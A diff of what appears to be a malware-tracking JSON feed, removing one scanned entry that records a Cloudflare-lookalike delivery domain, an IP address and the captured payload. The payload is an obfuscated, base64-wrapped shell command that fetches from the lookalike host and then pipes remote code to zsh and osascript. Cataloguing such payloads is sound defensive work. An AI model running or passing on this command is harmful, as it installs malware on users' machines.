@@ -1001,20 +1001,5 @@
     ],
     "ReportId": "cmxhgdjo901b80oml9tcgwh64",
     "ScannedAt": "2026-12-10T11:07:37.893000+00:00"
-  },
-  {
-    "UrlDomain": "sfevents.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "23.229.226.40"
-    ],
-    "Related": [],
-    "Payload": "_fa36=bf48d5;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC8xYWY1MGJmOTIxYmNiN2I2YzNjOGZhZDE0NzVmZjZlMjQxNWMyZmY4NzdmOWVkZWVkMDM2MjY5ZDk1MjZiYjZhJyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxhfmesw01ap0omlv49v3cdr",
-    "ScannedAt": "2026-12-10T10:46:31.850000+00:00"
   }
 ]
